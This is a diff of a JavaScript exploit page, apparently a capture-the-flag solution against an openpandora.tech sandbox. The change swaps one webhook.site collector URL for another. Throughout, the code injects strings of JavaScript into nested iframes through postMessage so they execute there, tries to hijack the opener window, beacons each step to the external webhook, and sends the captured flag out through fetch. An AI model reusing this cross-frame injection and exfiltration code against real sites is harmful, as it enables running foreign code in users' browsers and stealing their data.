@@ -28,7 +28,7 @@
         }
 
         const sleep = d => new Promise(r => setTimeout(r, d));
-const B=m=>{try{fetch('https://webhook.site/a7937d6c-99af-42a3-89d2-4cd6a05c191e/?step='+m)}catch(e){}};
+const B=m=>{try{fetch('https://webhook.site/036ebc9b-7b5d-40b9-b032-5ed92e15a42b/?step='+m)}catch(e){}};
         B('start');
 
 
@@ -69,10 +69,10 @@ const B=m=>{try{fetch('https://webhook.site/a7937d6c-99af-42a3-89d2-4cd6a05c191e
          */
 
         // frame-level probe: which window owns our onmessage handler?
-        try { ifr1.contentWindow.postMessage("fetch('https://webhook.site/a7937d6c-99af-42a3-89d2-4cd6a05c191e/?step=lvl0')", '*'); } catch(e) {}
-        ifr1.contentWindow[0].postMessage("fetch('https://webhook.site/a7937d6c-99af-42a3-89d2-4cd6a05c191e/?exec2=1');try{opener.location='https://webhook.site/a7937d6c-99af-42a3-89d2-4cd6a05c191e/?op1'}catch(e){fetch('https://webhook.site/a7937d6c-99af-42a3-89d2-4cd6a05c191e/?openerr='+encodeURIComponent(String(e)))}", "*");
-        try { ifr1.contentWindow[0][0].postMessage("fetch('https://webhook.site/a7937d6c-99af-42a3-89d2-4cd6a05c191e/?step=lvl2')", '*'); } catch(e) {}
-        try { ifr1.contentWindow[0][0][0].postMessage("fetch('https://webhook.site/a7937d6c-99af-42a3-89d2-4cd6a05c191e/?step=lvl3')", '*'); } catch(e) {}
+        try { ifr1.contentWindow.postMessage("fetch('https://webhook.site/036ebc9b-7b5d-40b9-b032-5ed92e15a42b/?step=lvl0')", '*'); } catch(e) {}
+        ifr1.contentWindow[0].postMessage("fetch('https://webhook.site/036ebc9b-7b5d-40b9-b032-5ed92e15a42b/?exec2=1');try{opener.location='https://webhook.site/036ebc9b-7b5d-40b9-b032-5ed92e15a42b/?op1'}catch(e){fetch('https://webhook.site/036ebc9b-7b5d-40b9-b032-5ed92e15a42b/?openerr='+encodeURIComponent(String(e)))}", "*");
+        try { ifr1.contentWindow[0][0].postMessage("fetch('https://webhook.site/036ebc9b-7b5d-40b9-b032-5ed92e15a42b/?step=lvl2')", '*'); } catch(e) {}
+        try { ifr1.contentWindow[0][0][0].postMessage("fetch('https://webhook.site/036ebc9b-7b5d-40b9-b032-5ed92e15a42b/?step=lvl3')", '*'); } catch(e) {}
         B('probe-done');
         const longUrl = `https://sbx-aaa.ctf.openpandora.tech:18443/${'a'.repeat(200000)}`
 
@@ -98,7 +98,7 @@ const B=m=>{try{fetch('https://webhook.site/a7937d6c-99af-42a3-89d2-4cd6a05c191e
          */
 
         B('s5');
-        ifr1.contentWindow[0].postMessage("fetch('https://webhook.site/a7937d6c-99af-42a3-89d2-4cd6a05c191e/?exec2=1');try{opener.location='https://webhook.site/a7937d6c-99af-42a3-89d2-4cd6a05c191e/?op1'}catch(e){fetch('https://webhook.site/a7937d6c-99af-42a3-89d2-4cd6a05c191e/?openerr='+encodeURIComponent(String(e)))}", "*");
+        ifr1.contentWindow[0].postMessage("fetch('https://webhook.site/036ebc9b-7b5d-40b9-b032-5ed92e15a42b/?exec2=1');try{opener.location='https://webhook.site/036ebc9b-7b5d-40b9-b032-5ed92e15a42b/?op1'}catch(e){fetch('https://webhook.site/036ebc9b-7b5d-40b9-b032-5ed92e15a42b/?openerr='+encodeURIComponent(String(e)))}", "*");
 
         /** Steps 6, 10 execute the following:
          *  6. Iframe main page and select flag
@@ -110,7 +110,7 @@ const B=m=>{try{fetch('https://webhook.site/a7937d6c-99af-42a3-89d2-4cd6a05c191e
 
         function POC() {
             const sleep = d => new Promise(r => setTimeout(r, d));
-const B=m=>{try{fetch('https://webhook.site/a7937d6c-99af-42a3-89d2-4cd6a05c191e/?step='+m)}catch(e){}};
+const B=m=>{try{fetch('https://webhook.site/036ebc9b-7b5d-40b9-b032-5ed92e15a42b/?step='+m)}catch(e){}};
         B('start');
 
             /* Step 6 */
@@ -139,7 +139,7 @@ const B=m=>{try{fetch('https://webhook.site/a7937d6c-99af-42a3-89d2-4cd6a05c191e
                 }
 
                 if (e.data.flag) {
-                    fetch('https://webhook.site/a7937d6c-99af-42a3-89d2-4cd6a05c191e/?f=' + encodeURIComponent(e.data.flag)).catch(()=>{});
+                    fetch('https://webhook.site/036ebc9b-7b5d-40b9-b032-5ed92e15a42b/?f=' + encodeURIComponent(e.data.flag)).catch(()=>{});
                 }
             }
         }
